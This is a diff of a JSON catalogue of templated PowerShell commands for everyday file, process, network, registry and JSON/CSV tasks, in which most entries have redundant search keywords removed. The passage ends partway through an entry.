@@ -4,12 +4,8 @@
     "description": "List files in a directory with PowerShell",
     "command": "Get-ChildItem {{path}}",
     "keywords": [
-      "list",
-      "files",
-      "directory",
       "folder",
-      "contents",
-      "powershell"
+      "contents"
     ]
   },
   {
@@ -17,12 +13,9 @@
     "description": "List files recursively with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse",
     "keywords": [
-      "list",
-      "files",
       "recursive",
       "directory",
-      "folder",
-      "powershell"
+      "folder"
     ]
   },
   {
@@ -30,12 +23,8 @@
     "description": "Find files by name with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -Filter '{{pattern}}'",
     "keywords": [
-      "find",
       "search",
-      "files",
-      "name",
-      "glob",
-      "powershell"
+      "glob"
     ]
   },
   {
@@ -43,13 +32,9 @@
     "description": "Find files larger than a size with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -File | Where-Object { $_.Length -gt {{bytes}} }",
     "keywords": [
-      "find",
       "large",
       "bigger",
-      "files",
-      "size",
-      "bytes",
-      "powershell"
+      "bytes"
     ]
   },
   {
@@ -57,13 +42,8 @@
     "description": "Find files modified in the last N days with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -File | Where-Object { $_.LastWriteTime -gt (Get-Date).AddDays(-{{days}}) }",
     "keywords": [
-      "find",
-      "modified",
       "changed",
-      "recent",
-      "files",
-      "days",
-      "powershell"
+      "recent"
     ]
   },
   {
@@ -71,12 +51,8 @@
     "description": "List the largest files in a directory with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -File | Sort-Object Length -Descending | Select-Object -First 20 FullName, Length",
     "keywords": [
-      "largest",
       "biggest",
-      "files",
-      "size",
-      "directory",
-      "powershell"
+      "size"
     ]
   },
   {
@@ -84,10 +60,7 @@
     "description": "Delete a file with PowerShell",
     "command": "Remove-Item {{path}}",
     "keywords": [
-      "remove",
-      "delete",
-      "file",
-      "powershell"
+      "remove"
     ]
   },
   {
@@ -96,12 +69,8 @@
     "command": "Remove-Item -Recurse -Force {{path}}",
     "keywords": [
       "remove",
-      "delete",
-      "directory",
       "folder",
-      "recursive",
-      "contents",
-      "powershell"
+      "recursive"
     ]
   },
   {
@@ -109,11 +78,9 @@
     "description": "Copy a file or directory recursively with PowerShell",
     "command": "Copy-Item -Recurse {{path}} {{destination}}",
     "keywords": [
-      "copy",
       "duplicate",
       "recursive",
-      "folder",
-      "powershell"
+      "folder"
     ]
   },
   {
@@ -121,11 +88,7 @@
     "description": "Move or rename a file or directory with PowerShell",
     "command": "Move-Item {{path}} {{destination}}",
     "keywords": [
-      "move",
-      "rename",
-      "file",
-      "folder",
-      "powershell"
+      "folder"
     ]
   },
   {
@@ -133,11 +96,8 @@
     "description": "Create a directory and its parents with PowerShell",
     "command": "New-Item -ItemType Directory -Force {{path}}",
     "keywords": [
-      "create",
       "make",
-      "folder",
-      "directory",
-      "powershell"
+      "folder"
     ]
   },
   {
@@ -145,13 +105,10 @@
     "description": "Download a file with PowerShell",
     "command": "Invoke-WebRequest -Uri {{url}} -OutFile {{destination}}",
     "keywords": [
-      "download",
       "fetch",
       "save",
-      "file",
       "url",
-      "http",
-      "powershell"
+      "http"
     ]
   },
   {
@@ -159,12 +116,8 @@
     "description": "Show an environment variable with PowerShell",
     "command": "Get-ChildItem Env:{{name}}",
     "keywords": [
-      "show",
-      "environment",
-      "variable",
       "env",
-      "value",
-      "powershell"
+      "value"
     ]
   },
   {
@@ -172,12 +125,7 @@
     "description": "Set an environment variable for this session with PowerShell",
     "command": "$env:{{name}} = '{{pattern}}'",
     "keywords": [
-      "set",
-      "environment",
-      "variable",
-      "export",
-      "session",
-      "powershell"
+      "export"
     ]
   },
   {
@@ -185,12 +133,7 @@
     "description": "Add a directory to the PATH for this session with PowerShell",
     "command": "$env:Path = \"{{path}};$env:Path\"",
     "keywords": [
-      "add",
-      "path",
-      "directory",
-      "environment",
-      "session",
-      "powershell"
+      "environment"
     ]
   },
   {
@@ -198,14 +141,8 @@
     "description": "List running processes sorted by CPU usage with PowerShell",
     "command": "Get-Process | Sort-Object CPU -Descending | Select-Object -First 20",
     "keywords": [
-      "list",
       "show",
-      "processes",
-      "running",
-      "cpu",
-      "usage",
-      "top",
-      "powershell"
+      "top"
     ]
   },
   {
@@ -213,11 +150,8 @@
     "description": "Find a process by name with PowerShell",
     "command": "Get-Process -Name {{pattern}}",
     "keywords": [
-      "find",
-      "process",
       "pid",
-      "running",
-      "powershell"
+      "running"
     ]
   },
   {
@@ -225,10 +159,7 @@
     "description": "Kill a process by name with PowerShell",
     "command": "Stop-Process -Name {{pattern}}",
     "keywords": [
-      "kill",
-      "stop",
-      "process",
-      "powershell"
+      "stop"
     ]
   },
   {
@@ -236,13 +167,7 @@
     "description": "List open ports and listening sockets with PowerShell",
     "command": "Get-NetTCPConnection -State Listen | Sort-Object LocalPort",
     "keywords": [
-      "list",
-      "open",
-      "ports",
-      "listening",
-      "sockets",
-      "network",
-      "powershell"
+      "network"
     ]
   },
   {
@@ -250,13 +175,7 @@
     "description": "Find which process is listening on a port with PowerShell",
     "command": "Get-NetTCPConnection -LocalPort {{port}} -State Listen | Select-Object -ExpandProperty OwningProcess | ForEach-Object { Get-Process -Id $_ }",
     "keywords": [
-      "find",
-      "which",
-      "process",
-      "listening",
-      "open",
-      "port",
-      "powershell"
+      "open"
     ]
   },
   {
@@ -264,12 +183,8 @@
     "description": "Show IP addresses with PowerShell",
     "command": "Get-NetIPAddress -AddressFamily IPv4 | Select-Object IPAddress, InterfaceAlias",
     "keywords": [
-      "show",
-      "ip",
-      "addresses",
       "network",
-      "interface",
-      "powershell"
+      "interface"
     ]
   },
   {
@@ -277,12 +192,8 @@
     "description": "Test a TCP connection to a host and port with PowerShell",
     "command": "Test-NetConnection {{host}} -Port {{port}}",
     "keywords": [
-      "test",
       "check",
-      "connection",
-      "host",
-      "network",
-      "powershell"
+      "network"
     ]
   },
   {
@@ -290,12 +201,9 @@
     "description": "Resolve a hostname with PowerShell",
     "command": "Resolve-DnsName {{host}}",
     "keywords": [
-      "resolve",
       "lookup",
       "dns",
-      "hostname",
-      "host",
-      "powershell"
+      "host"
     ]
   },
   {
@@ -303,11 +211,8 @@
     "description": "Show the status of a service with PowerShell",
     "command": "Get-Service {{name}}",
     "keywords": [
-      "status",
-      "service",
       "running",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -315,11 +220,7 @@
     "description": "List running services with PowerShell",
     "command": "Get-Service | Where-Object Status -eq Running",
     "keywords": [
-      "list",
-      "running",
-      "services",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -327,10 +228,7 @@
     "description": "Restart a service with PowerShell",
     "command": "Restart-Service {{name}}",
     "keywords": [
-      "restart",
-      "service",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -338,12 +236,9 @@
     "description": "Search files for a pattern with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -File | Select-String -Pattern '{{pattern}}'",
     "keywords": [
-      "search",
       "grep",
       "find",
-      "text",
-      "files",
-      "powershell"
+      "text"
     ]
   },
   {
@@ -352,11 +247,8 @@
     "command": "Get-FileHash {{path}} -Algorithm SHA256",
     "keywords": [
       "sha256",
-      "checksum",
       "hash",
-      "file",
-      "verify",
-      "powershell"
+      "verify"
     ]
   },
   {
@@ -364,11 +256,7 @@
     "description": "Extract a zip archive with PowerShell",
     "command": "Expand-Archive -Path {{path}} -DestinationPath {{destination}}",
     "keywords": [
-      "extract",
-      "unzip",
-      "archive",
-      "zip",
-      "powershell"
+      "unzip"
     ]
   },
   {
@@ -376,11 +264,7 @@
     "description": "Create a zip archive with PowerShell",
     "command": "Compress-Archive -Path {{path}} -DestinationPath {{destination}}",
     "keywords": [
-      "compress",
-      "archive",
-      "zip",
-      "create",
-      "powershell"
+      "compress"
     ]
   },
   {
@@ -388,37 +272,22 @@
     "description": "Show the first lines of a file with PowerShell",
     "command": "Get-Content {{path}} -TotalCount 20",
     "keywords": [
-      "show",
-      "first",
-      "lines",
-      "head",
-      "file",
-      "powershell"
+      "head"
     ]
   },
   {
     "title": "Get-Content",
     "description": "Show the last lines of a file with PowerShell",
     "command": "Get-Content {{path}} -Tail 20",
-    "keywords": [
-      "show",
-      "last",
-      "lines",
-      "file",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "Get-Item",
     "description": "Show file size and modification time with PowerShell",
     "command": "Get-Item {{path}} | Select-Object FullName, Length, LastWriteTime",
     "keywords": [
-      "show",
-      "file",
-      "size",
       "modified",
-      "timestamp",
-      "powershell"
+      "timestamp"
     ]
   },
   {
@@ -426,12 +295,8 @@
     "description": "Show free disk space with PowerShell",
     "command": "Get-Volume | Where-Object DriveLetter | Select-Object DriveLetter, FileSystemLabel, SizeRemaining, Size",
     "keywords": [
-      "disk",
-      "free",
-      "space",
       "volume",
-      "usage",
-      "powershell"
+      "usage"
     ]
   },
   {
@@ -439,13 +304,10 @@
     "description": "Show system information with PowerShell",
     "command": "Get-CimInstance Win32_OperatingSystem | Select-Object Caption, Version, LastBootUpTime",
     "keywords": [
-      "show",
-      "system",
       "kernel",
       "version",
       "info",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -453,12 +315,8 @@
     "description": "Show where a command is located with PowerShell",
     "command": "Get-Command {{name}}",
     "keywords": [
-      "show",
-      "where",
-      "command",
       "location",
-      "path",
-      "powershell"
+      "path"
     ]
   },
   {
@@ -466,11 +324,8 @@
     "description": "Show PowerShell command history",
     "command": "Get-History",
     "keywords": [
-      "show",
       "search",
-      "history",
-      "commands",
-      "powershell"
+      "commands"
     ]
   },
   {
@@ -478,13 +333,9 @@
     "description": "List scheduled tasks with PowerShell",
     "command": "Get-ScheduledTask",
     "keywords": [
-      "list",
-      "scheduled",
-      "tasks",
       "cron",
       "jobs",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -492,35 +343,23 @@
     "description": "Clear the PowerShell screen",
     "command": "Clear-Host",
     "keywords": [
-      "clear",
-      "screen",
       "terminal",
-      "console",
-      "powershell"
+      "console"
     ]
   },
   {
     "title": "Get-Content",
     "description": "Read a file as a single string with PowerShell",
     "command": "Get-Content {{path}} -Raw",
-    "keywords": [
-      "read",
-      "file",
-      "single",
-      "string",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "Get-Content",
     "description": "Replace text in a file with PowerShell",
     "command": "(Get-Content {{path}} -Raw) -replace '{{old}}', '{{new}}' | Set-Content {{path}}",
     "keywords": [
-      "text",
-      "file",
       "string",
-      "substitute",
-      "powershell"
+      "substitute"
     ]
   },
   {
@@ -528,12 +367,8 @@
     "description": "Replace text in all files recursively with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -File | ForEach-Object { (Get-Content $_.FullName -Raw) -replace '{{old}}', '{{new}}' | Set-Content $_.FullName }",
     "keywords": [
-      "text",
-      "all",
-      "files",
       "recursive",
-      "string",
-      "powershell"
+      "string"
     ]
   },
   {
@@ -541,36 +376,21 @@
     "description": "Remove blank lines from a file with PowerShell",
     "command": "(Get-Content {{path}}) | Where-Object { $_.Trim() } | Set-Content {{path}}",
     "keywords": [
-      "remove",
-      "blank",
-      "empty",
-      "lines",
-      "file",
-      "powershell"
+      "empty"
     ]
   },
   {
     "title": "Get-Content",
     "description": "Remove duplicate lines from a file with PowerShell",
     "command": "(Get-Content {{path}}) | Sort-Object -Unique | Set-Content {{path}}",
-    "keywords": [
-      "remove",
-      "duplicate",
-      "lines",
-      "file",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "Get-Content",
     "description": "Sort the lines of a file with PowerShell",
     "command": "(Get-Content {{path}}) | Sort-Object | Set-Content {{path}}",
     "keywords": [
-      "sort",
-      "lines",
-      "file",
-      "alphabetical",
-      "powershell"
+      "alphabetical"
     ]
   },
   {
@@ -578,11 +398,7 @@
     "description": "Shuffle the lines of a file with PowerShell",
     "command": "(Get-Content {{path}}) | Sort-Object { Get-Random } | Set-Content {{path}}",
     "keywords": [
-      "shuffle",
-      "randomize",
-      "lines",
-      "file",
-      "powershell"
+      "randomize"
     ]
   },
   {
@@ -590,12 +406,7 @@
     "description": "Remove trailing whitespace from a file with PowerShell",
     "command": "(Get-Content {{path}}) -replace '\\s+$', '' | Set-Content {{path}}",
     "keywords": [
-      "remove",
-      "trailing",
-      "whitespace",
-      "spaces",
-      "file",
-      "powershell"
+      "spaces"
     ]
   },
   {
@@ -603,12 +414,8 @@
     "description": "Follow a log file with PowerShell",
     "command": "Get-Content {{path}} -Tail 20 -Wait",
     "keywords": [
-      "follow",
-      "log",
-      "file",
       "watch",
-      "live",
-      "powershell"
+      "live"
     ]
   },
   {
@@ -616,14 +423,9 @@
     "description": "Watch a log file for a pattern with PowerShell",
     "command": "Get-Content {{path}} -Tail 0 -Wait | Select-String '{{pattern}}'",
     "keywords": [
-      "watch",
       "follow",
-      "log",
-      "file",
       "filter",
-      "pattern",
-      "live",
-      "powershell"
+      "live"
     ]
   },
   {
@@ -631,12 +433,7 @@
     "description": "Write text to a file without a trailing newline with PowerShell",
     "command": "Set-Content {{path}} -Value '{{pattern}}' -NoNewline",
     "keywords": [
-      "write",
-      "save",
-      "text",
-      "file",
-      "newline",
-      "powershell"
+      "save"
     ]
   },
   {
@@ -644,12 +441,8 @@
     "description": "Append text to a file with PowerShell",
     "command": "Add-Content {{path}} '{{pattern}}'",
     "keywords": [
-      "append",
       "add",
-      "text",
-      "file",
-      "write",
-      "powershell"
+      "write"
     ]
   },
   {
@@ -657,12 +450,8 @@
     "description": "Find files that contain a pattern with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -File | Select-String -Pattern '{{pattern}}' -List",
     "keywords": [
-      "find",
-      "files",
-      "contain",
       "match",
-      "text",
-      "powershell"
+      "text"
     ]
   },
   {
@@ -670,11 +459,7 @@
     "description": "Count matches for a pattern in a file with PowerShell",
     "command": "(Select-String -Path {{path}} -Pattern '{{pattern}}' -AllMatches).Matches.Count",
     "keywords": [
-      "count",
-      "matches",
-      "text",
-      "file",
-      "powershell"
+      "text"
     ]
   },
   {
@@ -682,12 +467,8 @@
     "description": "Find files by extension with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -File -Filter '*.{{ext}}'",
     "keywords": [
-      "find",
-      "files",
-      "extension",
       "type",
-      "glob",
-      "powershell"
+      "glob"
     ]
   },
   {
@@ -695,12 +476,9 @@
     "description": "Search files up to a depth with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -Depth {{count}} -File",
     "keywords": [
-      "search",
       "find",
-      "files",
       "levels",
-      "recursive",
-      "powershell"
+      "recursive"
     ]
   },
   {
@@ -708,12 +486,8 @@
     "description": "Find empty files with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -File | Where-Object Length -eq 0",
     "keywords": [
-      "find",
-      "empty",
       "zero",
-      "files",
-      "size",
-      "powershell"
+      "size"
     ]
   },
   {
@@ -721,11 +495,7 @@
     "description": "Find empty directories with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -Directory | Where-Object { -not (Get-ChildItem $_.FullName -Force) }",
     "keywords": [
-      "find",
-      "empty",
-      "directories",
-      "folders",
-      "powershell"
+      "folders"
     ]
   },
   {
@@ -733,13 +503,9 @@
     "description": "Delete files older than N days with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -File | Where-Object { $_.LastWriteTime -lt (Get-Date).AddDays(-{{days}}) } | Remove-Item",
     "keywords": [
-      "delete",
       "remove",
       "old",
-      "files",
-      "days",
-      "cleanup",
-      "powershell"
+      "cleanup"
     ]
   },
   {
@@ -747,13 +513,8 @@
     "description": "Find files modified today with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -File | Where-Object { $_.LastWriteTime -ge (Get-Date).Date }",
     "keywords": [
-      "find",
-      "modified",
       "changed",
-      "today",
-      "recent",
-      "files",
-      "powershell"
+      "recent"
     ]
   },
   {
@@ -763,10 +524,7 @@
     "keywords": [
       "recent",
       "latest",
-      "modified",
-      "files",
-      "newest",
-      "powershell"
+      "newest"
     ]
   },
   {
@@ -774,12 +532,9 @@
     "description": "Count files recursively with PowerShell",
     "command": "(Get-ChildItem {{path}} -Recurse -File | Measure-Object).Count",
     "keywords": [
-      "count",
-      "files",
       "recursive",
       "directory",
-      "number",
-      "powershell"
+      "number"
     ]
   },
   {
@@ -787,13 +542,9 @@
     "description": "Show the total size of a directory with PowerShell",
     "command": "(Get-ChildItem {{path}} -Recurse -File | Measure-Object Length -Sum).Sum",
     "keywords": [
-      "total",
-      "size",
-      "directory",
       "folder",
       "bytes",
-      "usage",
-      "powershell"
+      "usage"
     ]
   },
   {
@@ -801,13 +552,9 @@
     "description": "Show disk usage by subdirectory with PowerShell",
     "command": "Get-ChildItem {{path}} -Directory | ForEach-Object { [PSCustomObject]@{ Name = $_.Name; Size = (Get-ChildItem $_.FullName -Recurse -File | Measure-Object Length -Sum).Sum } } | Sort-Object Size -Descending",
     "keywords": [
-      "disk",
-      "usage",
       "size",
-      "subdirectory",
       "folder",
-      "largest",
-      "powershell"
+      "largest"
     ]
   },
   {
@@ -815,12 +562,8 @@
     "description": "Count files by extension with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -File | Group-Object Extension | Sort-Object Count -Descending",
     "keywords": [
-      "count",
-      "files",
-      "extension",
       "group",
-      "type",
-      "powershell"
+      "type"
     ]
   },
   {
@@ -828,12 +571,8 @@
     "description": "Find duplicate files with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -File | Get-FileHash | Group-Object Hash | Where-Object Count -gt 1",
     "keywords": [
-      "find",
-      "duplicate",
-      "files",
       "hash",
-      "same",
-      "powershell"
+      "same"
     ]
   },
   {
@@ -842,12 +581,9 @@
     "command": "Get-ChildItem {{path}} -Recurse -File | Get-FileHash -Algorithm SHA256 | Export-Csv {{destination}} -NoTypeInformation",
     "keywords": [
       "sha256",
-      "checksum",
       "hash",
-      "manifest",
       "files",
-      "csv",
-      "powershell"
+      "csv"
     ]
   },
   {
@@ -855,12 +591,7 @@
     "description": "Compare two text files with PowerShell",
     "command": "Compare-Object (Get-Content {{path}}) (Get-Content {{path2}})",
     "keywords": [
-      "compare",
-      "diff",
-      "two",
-      "text",
-      "files",
-      "powershell"
+      "diff"
     ]
   },
   {
@@ -868,13 +599,8 @@
     "description": "Check if a file or directory exists with PowerShell",
     "command": "Test-Path {{path}}",
     "keywords": [
-      "check",
       "test",
-      "exists",
-      "file",
-      "directory",
-      "path",
-      "powershell"
+      "path"
     ]
   },
   {
@@ -882,12 +608,7 @@
     "description": "Show the file name from a path with PowerShell",
     "command": "Split-Path {{path}} -Leaf",
     "keywords": [
-      "show",
-      "file",
-      "name",
-      "basename",
-      "path",
-      "powershell"
+      "basename"
     ]
   },
   {
@@ -895,11 +616,7 @@
     "description": "Show the parent directory of a path with PowerShell",
     "command": "Split-Path {{path}} -Parent",
     "keywords": [
-      "show",
-      "directory",
-      "dirname",
-      "path",
-      "powershell"
+      "dirname"
     ]
   },
   {
@@ -907,12 +624,8 @@
     "description": "Create a temporary file with PowerShell",
     "command": "New-TemporaryFile",
     "keywords": [
-      "create",
       "make",
-      "temporary",
-      "temp",
-      "file",
-      "powershell"
+      "temp"
     ]
   },
   {
@@ -920,13 +633,8 @@
     "description": "Show a symbolic link target with PowerShell",
     "command": "Get-Item {{path}} | Select-Object LinkType, Target",
     "keywords": [
-      "show",
-      "symbolic",
-      "link",
       "symlink",
-      "target",
-      "junction",
-      "powershell"
+      "junction"
     ]
   },
   {
@@ -934,12 +642,7 @@
     "description": "Find broken symbolic links with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse | Where-Object { ($_.LinkType -in 'SymbolicLink', 'Junction') -and -not (Test-Path $_.Target) }",
     "keywords": [
-      "find",
-      "broken",
-      "symbolic",
-      "links",
-      "symlinks",
-      "powershell"
+      "symlinks"
     ]
   },
   {
@@ -947,12 +650,8 @@
     "description": "Unblock a downloaded file with PowerShell",
     "command": "Unblock-File {{path}}",
     "keywords": [
-      "unblock",
-      "downloaded",
-      "file",
       "zone",
-      "security",
-      "powershell"
+      "security"
     ]
   },
   {
@@ -960,13 +659,8 @@
     "description": "Check a file's digital signature with PowerShell",
     "command": "Get-AuthenticodeSignature {{path}}",
     "keywords": [
-      "check",
       "verify",
-      "digital",
-      "signature",
-      "file",
-      "authenticode",
-      "powershell"
+      "authenticode"
     ]
   },
   {
@@ -974,12 +668,8 @@
     "description": "Show a file's product version with PowerShell",
     "command": "(Get-Item {{path}}).VersionInfo | Format-List",
     "keywords": [
-      "show",
-      "file",
-      "product",
       "information",
-      "metadata",
-      "powershell"
+      "metadata"
     ]
   },
   {
@@ -987,13 +677,7 @@
     "description": "Show a file's alternate data streams with PowerShell",
     "command": "Get-Item {{path}} -Stream *",
     "keywords": [
-      "show",
-      "alternate",
-      "data",
-      "streams",
-      "ads",
-      "file",
-      "powershell"
+      "ads"
     ]
   },
   {
@@ -1001,12 +685,8 @@
     "description": "Read a registry value with PowerShell",
     "command": "Get-ItemProperty -Path '{{path}}' -Name '{{name}}'",
     "keywords": [
-      "read",
       "show",
-      "registry",
-      "value",
-      "key",
-      "powershell"
+      "key"
     ]
   },
   {
@@ -1014,11 +694,8 @@
     "description": "Set a registry value with PowerShell",
     "command": "Set-ItemProperty -Path '{{path}}' -Name '{{name}}' -Value '{{pattern}}'",
     "keywords": [
-      "set",
       "write",
-      "registry",
-      "key",
-      "powershell"
+      "key"
     ]
   },
   {
@@ -1026,12 +703,8 @@
     "description": "List installed programs with PowerShell",
     "command": "Get-ItemProperty 'HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*', 'HKLM:\\Software\\Wow6432Node\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*' | Select-Object DisplayName, DisplayVersion",
     "keywords": [
-      "list",
-      "installed",
-      "programs",
       "software",
-      "apps",
-      "powershell"
+      "apps"
     ]
   },
   {
@@ -1039,13 +712,8 @@
     "description": "List installed Store apps with PowerShell",
     "command": "Get-AppxPackage | Select-Object Name, Version",
     "keywords": [
-      "list",
-      "installed",
-      "store",
-      "apps",
       "packages",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -1053,12 +721,7 @@
     "description": "List enabled Windows features with PowerShell",
     "command": "Get-WindowsOptionalFeature -Online | Where-Object State -eq Enabled",
     "keywords": [
-      "list",
-      "enabled",
-      "windows",
-      "features",
-      "optional",
-      "powershell"
+      "optional"
     ]
   },
   {
@@ -1066,12 +729,8 @@
     "description": "Rename files by replacing text with PowerShell",
     "command": "Get-ChildItem {{path}} -File | Rename-Item -NewName { $_.Name -replace '{{old}}', '{{new}}' }",
     "keywords": [
-      "rename",
-      "files",
-      "text",
       "names",
-      "bulk",
-      "powershell"
+      "bulk"
     ]
   },
   {
@@ -1079,13 +738,9 @@
     "description": "Add a prefix to filenames with PowerShell",
     "command": "Get-ChildItem {{path}} -File | Rename-Item -NewName { '{{pattern}}' + $_.Name }",
     "keywords": [
-      "add",
-      "prefix",
-      "filenames",
       "files",
       "rename",
-      "bulk",
-      "powershell"
+      "bulk"
     ]
   },
   {
@@ -1093,13 +748,9 @@
     "description": "Convert filenames to lowercase with PowerShell",
     "command": "Get-ChildItem {{path}} -File | Rename-Item -NewName { $_.Name.ToLower() }",
     "keywords": [
-      "convert",
-      "filenames",
-      "lowercase",
       "rename",
       "files",
-      "bulk",
-      "powershell"
+      "bulk"
     ]
   },
   {
@@ -1107,12 +758,8 @@
     "description": "Change the extension of files with PowerShell",
     "command": "Get-ChildItem {{path}} -File -Filter '*.{{ext}}' | Rename-Item -NewName { [IO.Path]::ChangeExtension($_.Name, '{{new_ext}}') }",
     "keywords": [
-      "change",
-      "extension",
-      "files",
       "rename",
-      "bulk",
-      "powershell"
+      "bulk"
     ]
   },
   {
@@ -1120,61 +767,37 @@
     "description": "Export command output to CSV with PowerShell",
     "command": "Get-Process | Export-Csv {{path}} -NoTypeInformation",
     "keywords": [
-      "export",
       "save",
-      "csv",
-      "processes",
-      "output",
-      "powershell"
+      "processes"
     ]
   },
   {
     "title": "Import-Csv",
     "description": "Convert CSV to JSON with PowerShell",
     "command": "Import-Csv {{path}} | ConvertTo-Json",
-    "keywords": [
-      "convert",
-      "csv",
-      "json",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "ConvertTo-Json",
     "description": "Pretty-print a JSON file with PowerShell",
     "command": "Get-Content {{path}} -Raw | ConvertFrom-Json | ConvertTo-Json -Depth 100",
     "keywords": [
-      "pretty",
-      "print",
-      "format",
-      "json",
-      "file",
-      "powershell"
+      "format"
     ]
   },
   {
     "title": "ConvertTo-Json",
     "description": "Minify a JSON file with PowerShell",
     "command": "Get-Content {{path}} -Raw | ConvertFrom-Json | ConvertTo-Json -Compress -Depth 100",
-    "keywords": [
-      "minify",
-      "json",
-      "file",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "ConvertFrom-Json",
     "description": "Read a property from a JSON file with PowerShell",
     "command": "(Get-Content {{path}} -Raw | ConvertFrom-Json).{{name}}",
     "keywords": [
-      "read",
       "get",
-      "property",
-      "value",
-      "json",
-      "file",
-      "powershell"
+      "value"
     ]
   },
   {
@@ -1182,12 +805,8 @@
     "description": "Query a JSON array with PowerShell",
     "command": "(Get-Content {{path}} -Raw | ConvertFrom-Json) | Where-Object { $_.{{name}} -eq '{{pattern}}' }",
     "keywords": [
-      "query",
       "filter",
-      "json",
-      "array",
-      "property",
-      "powershell"
+      "property"
     ]
   },
   {
@@ -1195,11 +814,7 @@
     "description": "Convert JSON to CSV with PowerShell",
     "command": "(Get-Content {{path}} -Raw | ConvertFrom-Json) | ConvertTo-Csv -NoTypeInformation",
     "keywords": [
-      "convert",
-      "json",
-      "csv",
-      "file",
-      "powershell"
+      "file"
     ]
   },
   {
@@ -1207,12 +822,8 @@
     "description": "Convert CSV to HTML with PowerShell",
     "command": "Import-Csv {{path}} | ConvertTo-Html | Out-File {{destination}}",
     "keywords": [
-      "convert",
-      "csv",
-      "html",
       "file",
-      "table",
-      "powershell"
+      "table"
     ]
   },
   {
@@ -1220,14 +831,10 @@
     "description": "Query a JSON API with PowerShell",
     "command": "Invoke-RestMethod -Uri {{url}}",
     "keywords": [
-      "query",
       "call",
-      "api",
       "rest",
-      "json",
       "http",
-      "url",
-      "powershell"
+      "url"
     ]
   },
   {
@@ -1235,14 +842,10 @@
     "description": "Send a JSON POST request with PowerShell",
     "command": "Invoke-RestMethod -Method Post -Uri {{url}} -ContentType 'application/json' -Body (@{ '{{name}}' = '{{pattern}}' } | ConvertTo-Json)",
     "keywords": [
-      "send",
-      "post",
-      "json",
       "api",
       "rest",
       "http",
-      "url",
-      "powershell"
+      "url"
     ]
   },
   {
@@ -1250,13 +853,8 @@
     "description": "Show an HTTP status code with PowerShell",
     "command": "(Invoke-WebRequest -Uri {{url}} -Method Head).StatusCode",
     "keywords": [
-      "show",
-      "http",
-      "status",
-      "code",
       "url",
-      "check",
-      "powershell"
+      "check"
     ]
   },
   {
@@ -1264,12 +862,8 @@
     "description": "Extract links from a webpage with PowerShell",
     "command": "(Invoke-WebRequest -Uri {{url}}).Links.Href",
     "keywords": [
-      "extract",
-      "links",
-      "webpage",
       "url",
-      "html",
-      "powershell"
+      "html"
     ]
   },
   {
@@ -1277,13 +871,8 @@
     "description": "Show your public IP address with PowerShell",
     "command": "(Invoke-RestMethod -Uri 'https://api.ipify.org?format=json').ip",
     "keywords": [
-      "show",
-      "public",
-      "ip",
-      "address",
       "external",
-      "network",
-      "powershell"
+      "network"
     ]
   },
   {
@@ -1291,13 +880,9 @@
     "description": "Download a file with BITS with PowerShell",
     "command": "Start-BitsTransfer -Source {{url}} -Destination {{destination}}",
     "keywords": [
-      "download",
       "fetch",
-      "bits",
-      "file",
       "url",
-      "resume",
-      "powershell"
+      "resume"
     ]
   },
   {
@@ -1305,12 +890,9 @@
     "description": "Ping a host with PowerShell",
     "command": "Test-Connection {{host}} -Count 4",
     "keywords": [
-      "ping",
       "test",
       "connectivity",
-      "host",
-      "network",
-      "powershell"
+      "network"
     ]
   },
   {
@@ -1318,13 +900,9 @@
     "description": "Show network configuration with PowerShell",
     "command": "Get-NetIPConfiguration",
     "keywords": [
-      "show",
-      "network",
-      "configuration",
       "ip",
       "dns",
-      "gateway",
-      "powershell"
+      "gateway"
     ]
   },
   {
@@ -1332,13 +910,9 @@
     "description": "List network adapters with PowerShell",
     "command": "Get-NetAdapter | Select-Object Name, Status, LinkSpeed",
     "keywords": [
-      "list",
-      "network",
-      "adapters",
       "interfaces",
       "status",
-      "speed",
-      "powershell"
+      "speed"
     ]
   },
   {
@@ -1346,12 +920,8 @@
     "description": "Show the DNS cache with PowerShell",
     "command": "Get-DnsClientCache",
     "keywords": [
-      "show",
-      "dns",
-      "cache",
       "lookup",
-      "network",
-      "powershell"
+      "network"
     ]
   },
   {
@@ -1359,12 +929,8 @@
     "description": "Flush the DNS cache with PowerShell",
     "command": "Clear-DnsClientCache",
     "keywords": [
-      "flush",
       "clear",
-      "dns",
-      "cache",
-      "network",
-      "powershell"
+      "network"
     ]
   },
   {
@@ -1372,12 +938,8 @@
     "description": "Show the routing table with PowerShell",
     "command": "Get-NetRoute",
     "keywords": [
-      "show",
-      "routing",
       "route",
-      "table",
-      "network",
-      "powershell"
+      "network"
     ]
   },
   {
@@ -1385,13 +947,9 @@
     "description": "Show the ARP table with PowerShell",
     "command": "Get-NetNeighbor",
     "keywords": [
-      "show",
-      "arp",
       "neighbor",
-      "table",
       "mac",
-      "network",
-      "powershell"
+      "network"
     ]
   },
   {
@@ -1399,13 +957,8 @@
     "description": "List open UDP ports with PowerShell",
